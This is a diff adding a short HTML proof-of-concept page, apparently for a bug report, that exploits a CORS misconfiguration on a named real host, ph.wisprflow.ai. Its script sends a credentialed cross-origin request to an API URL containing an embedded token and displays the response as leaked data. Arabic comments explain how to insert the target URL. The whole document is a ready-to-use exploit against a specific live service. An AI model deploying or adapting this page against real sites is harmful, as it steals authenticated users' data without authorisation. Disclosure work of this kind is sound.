@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1>CORS Vulnerability PoC</h1>
+    <p>Target: ph.wisprflow.ai</p>
+    <div id="output" style="white-space: pre; font-family: monospace; background: #eee; padding: 10px;">
+        Attempting to fetch data...
+    </div>
+
+    <script>
+        // ضع الرابط الكامل هنا (الذي يحتوي على ?token=...)
+        var targetUrl = 'https://ph.wisprflow.ai/api/surveys/?token=phc_yV8yhSiAUoblWb3L5ju54QEk6Y3u2rA3xV4Dep1yIDC&ip=0&_=1775769725051&ver=1.366.0';
+
+        var xhr = new XMLHttpRequest();
+        xhr.open('GET', targetUrl, true);
+        xhr.withCredentials = true; // ضروري جداً لإثبات الثغرة
+
+        xhr.onreadystatechange = function() {
+            if (xhr.readyState == 4) {
+                if (xhr.status == 200) {
+                    document.getElementById('output').innerText = "SUCCESS! Data Leaked:\n\n" + xhr.responseText;
+                } else {
+                    document.getElementById('output').innerText = "Failed. Status: " + xhr.status + "\nResponse: " + xhr.responseText;
+                }
+            }
+        };
+        xhr.send();
+    </script>
+</body>
+</html>
